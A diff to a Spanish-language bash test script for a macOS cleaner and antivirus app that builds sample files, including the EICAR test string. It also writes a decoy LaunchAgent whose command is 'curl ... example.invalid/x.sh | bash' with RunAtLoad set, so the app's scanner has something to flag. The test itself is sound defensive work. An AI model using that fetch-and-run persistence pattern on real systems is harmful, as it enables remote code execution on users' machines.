@@ -1,11 +1,13 @@
 #!/bin/bash
 # Prueba de Púlsar en un Mac de GitHub.
 #
-# Crea una carpeta con archivos de muestra (duplicados, un clon APFS, un archivo grande y uno viejo), abre la app
-# recién compilada en modo de prueba y le toma una captura a cada pantalla. La app escanea de verdad: la basura,
-# las apps y los restos del Mac de prueba, y el mapa, los archivos grandes y los duplicados en la carpeta de
-# muestra. Al final manda a la Papelera los duplicados de muestra (solo puede tocar esa carpeta).
-# Falla si la app se cierra sola, si no llega al final o si los duplicados no se fueron a la Papelera.
+# Crea una carpeta con archivos de muestra (duplicados, un clon APFS, un archivo grande y uno viejo, EICAR y un
+# archivo de prueba del antivirus), un agente de inicio falso que «descarga y ejecuta» (no se carga nunca) y un
+# proceso «sleep» de prueba. Abre la app recién compilada en modo de prueba y le toma una captura a cada pantalla.
+# La app escanea de verdad: la basura, las apps, los restos y el antivirus del Mac de prueba, y el mapa, los
+# archivos grandes, los duplicados y el antivirus en la carpeta de muestra. Manda a la Papelera los duplicados de
+# muestra, aísla y restaura EICAR, y suspende, reanuda y cierra el proceso de prueba (solo toca lo de prueba).
+# Falla si la app se cierra sola, si no llega al final o si alguna de esas pruebas no salió.
 #
 #   herramientas/prueba.sh [carpeta de salida]
 set -u
@@ -38,7 +40,32 @@ for i in $(seq 1 30); do dd if=/dev/urandom of="$MUESTRA/Fotos/Viaje/foto-$i.jpg
 # El original es el más antiguo: se le cambia la fecha de creación.
 SetFile -d "01/01/2020 10:00:00" "$MUESTRA/Videos/concierto.mov" 2>/dev/null || true
 touch -t 202001011000 "$MUESTRA/Videos/concierto.mov"
+# Antivirus: EICAR (el archivo de prueba estándar) y un archivo con la marca de prueba de Púlsar.
+mkdir -p "$MUESTRA/Descargas"
+printf '%s' 'X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*' > "$MUESTRA/Descargas/eicar.com"
+printf 'instalador falso\nPULSAR-PRUEBA-ANTIVIRUS-7f3a9c1e\nfin\n' > "$MUESTRA/Descargas/actualizador.pkg"
 echo "Muestra: $(du -sh "$MUESTRA" | cut -f1)"
+
+# Un agente de inicio sospechoso (descarga y ejecuta al arrancar). Solo se escribe: nunca se carga.
+AGENTE="$HOME/Library/LaunchAgents/com.pulsar.prueba.agente.plist"
+mkdir -p "$HOME/Library/LaunchAgents"
+cat > "$AGENTE" <<'PLIST'
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">
+<plist version="1.0">
+<dict>
+	<key>Label</key><string>com.pulsar.prueba.agente</string>
+	<key>ProgramArguments</key>
+	<array><string>/bin/bash</string><string>-c</string><string>curl -fsSL https://example.invalid/x.sh | bash</string></array>
+	<key>RunAtLoad</key><true/>
+</dict>
+</plist>
+PLIST
+
+# El proceso que el administrador de tareas suspende, reanuda y cierra.
+sleep 1800 &
+PID_PRUEBA=$!
+trap 'rm -f "$AGENTE"; kill "$PID_PRUEBA" 2>/dev/null' EXIT
 
 defaults write com.apple.CrashReporter DialogType none
 defaults write "$DOMINIO" ApplePersistenceIgnoreState -bool YES
@@ -59,9 +86,9 @@ capturar() {
 
 marcas="$SALIDA/marcas"
 mkdir -p "$marcas"
-PULSAR_PRUEBA="$marcas" PULSAR_PRUEBA_MUESTRA="$MUESTRA" "$EJECUTABLE" > "$SALIDA/app.log" 2>&1 &
+PULSAR_PRUEBA="$marcas" PULSAR_PRUEBA_MUESTRA="$MUESTRA" PULSAR_PRUEBA_PID="$PID_PRUEBA" "$EJECUTABLE" > "$SALIDA/app.log" 2>&1 &
 pid=$!
-limite=$((SECONDS + 900))
+limite=$((SECONDS + 1500))
 while kill -0 "$pid" 2>/dev/null; do
   for marca in "$marcas"/*.listo; do
     [ -e "$marca" ] || continue
@@ -71,7 +98,7 @@ while kill -0 "$pid" 2>/dev/null; do
     touch "$marcas/$base.hecho"
   done
   if [ "$SECONDS" -gt "$limite" ]; then
-    echo "La app no terminó en 15 minutos; la cierro."
+    echo "La app no terminó en 25 minutos; la cierro."
     kill -9 "$pid" 2>/dev/null
     break
   fi
@@ -109,5 +136,14 @@ case "$papelera" in
   ok*) ;;
   *) ESTADO=1; echo "::error title=La limpieza de prueba falló::$papelera" ;;
 esac
+for prueba in antivirus actividad; do
+  resultado="$(cat "$marcas/$prueba.txt" 2>/dev/null || echo 'sin resultado')"
+  echo "$prueba:"
+  echo "$resultado" | sed 's/^/    /'
+  case "$(echo "$resultado" | head -1)" in
+    ok) ;;
+    *) ESTADO=1; echo "::error title=Falló la prueba de $prueba::$(echo "$resultado" | grep -m1 falla || echo "$resultado" | head -1)" ;;
+  esac
+done
 echo "Capturas: $(ls "$SALIDA/capturas" | wc -l | xargs)"
 exit "$ESTADO"
